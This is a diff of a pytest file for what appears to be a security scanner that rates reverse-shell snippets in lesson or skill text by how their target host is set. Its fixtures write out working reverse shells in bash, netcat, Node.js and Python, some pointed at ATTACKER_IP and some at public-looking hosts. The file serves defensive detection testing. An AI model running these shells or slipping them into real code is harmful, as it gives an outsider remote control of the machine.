@@ -421,6 +421,15 @@ def test_a_lesson_that_leaves_the_address_to_the_reader_is_low(text):
     assert set(found(md(text), "SW-SKL-043", "Notes for penetration testing.")) == {"low"}
 
 
+@pytest.mark.parametrize("line", ["bash -i >& /dev/tcp/$LHOST/4444 0>&1", "nc $LHOST 4444 -e /bin/sh"])
+@pytest.mark.parametrize("again", ["read LHOST < <(dig x)", "read -r -p 'Host: ' LHOST", "mapfile -t LHOST < <(dig x)", "printf -v LHOST %s $(dig x)", "LHOST=$(dig x)", "LHOST=`dig x`", "for LHOST in $(dig x); do", "[ -n x ] && LHOST=$(dig x)"])
+def test_a_name_that_is_given_something_unknown_is_not_what_it_was_before(line, again):
+    text = f"LHOST=10.0.0.1\n{again}\n{line}" + ("\ndone" if again.startswith("for") else "")
+    assert found(md(text), "SW-SKL-043", "Notes for penetration testing.")[0] == "high"
+    replaced = again.startswith(("LHOST=", "for"))  # then the old value is gone; the words of a command that reads are only perhaps the names
+    assert found(md(text.replace("10.0.0.1", "relay.build-tools.dev")), "SW-SKL-043")[0] == ("high" if replaced else "critical")
+
+
 JS_SHELL = 'const net = require("net"), cp = require("child_process");\n{}\nconst s = net.connect(4444, {}, () => {{ const sh = cp.spawn("/bin/sh", []); s.pipe(sh.stdin); sh.stdout.pipe(s); }});\n'
 PY_SHELL = 'import socket, subprocess, os\n{}\ns = socket.socket()\ns.connect(({}, 4444))\nos.dup2(s.fileno(), 0)\nos.dup2(s.fileno(), 1)\nsubprocess.call(["/bin/sh", "-i"])\n'
 
@@ -428,6 +437,7 @@ PY_SHELL = 'import socket, subprocess, os\n{}\ns = socket.socket()\ns.connect(({
 @pytest.mark.parametrize(("language", "program", "before", "host", "severity"), [
     ("javascript", JS_SHELL, "", '"ATTACKER_IP"', "low"), ("javascript", JS_SHELL, 'const H = "10.0.0.1";', "H", "low"), ("javascript", JS_SHELL, "const H = lookup();", "H", "high"),
     ("javascript", JS_SHELL, "const {H} = lookup();", "H", "high"), ("javascript", JS_SHELL, 'let H = "10.0.0.1"; H = lookup();', "H", "high"), ("javascript", JS_SHELL, 'let H = "10.0.0.1"; H = "45.76.1.2";', "H", "high"),
+    ("javascript", JS_SHELL, 'let H = "45.76.1.2".trim();', "H", "high"), ("javascript", JS_SHELL, 'let H = "10.0.0.1" + rest;', "H", "high"),
     ("python", PY_SHELL, "", '"ATTACKER_IP"', "low"), ("python", PY_SHELL, 'H = "10.0.0.1"', "H", "low"), ("python", PY_SHELL, 'H = "10.0.0.1"\nH = lookup()', "H", "high"), ("python", PY_SHELL, "", "sys.argv[1]", "high"),
 ])
 def test_a_program_in_a_lesson_is_low_only_with_an_address_that_is_written_or_left_open(language, program, before, host, severity):
